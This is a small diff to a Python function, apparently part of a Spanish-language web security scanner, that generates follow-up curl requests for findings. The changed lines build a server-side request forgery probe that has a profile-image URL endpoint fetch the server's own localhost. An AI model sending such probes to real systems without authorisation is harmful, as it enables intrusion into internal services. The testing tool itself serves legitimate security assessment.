@@ -256,7 +256,8 @@ def acciones_seguimiento(hallazgo: dict, host: str,
         add("ssrf-subida", "encadenado:ssrf-propio",
             _curl(f"{base}/profile/image/url", "-X", "POST",
                   "-H", "Content-Type: application/json",
-                  "-d", f'{{"imageUrl":"{base}/robots.txt"}}'))
+                  "-d", f'{{"imageUrl":"http://localhost:'
+                        f'{puerto or 80}/robots.txt"}}'))
     if any(c in titulo for c in ("subida", "upload")):
         add("ssrf-subida", "encadenado:listado-subidas",
             _curl(f"{base}/rest/memories"))
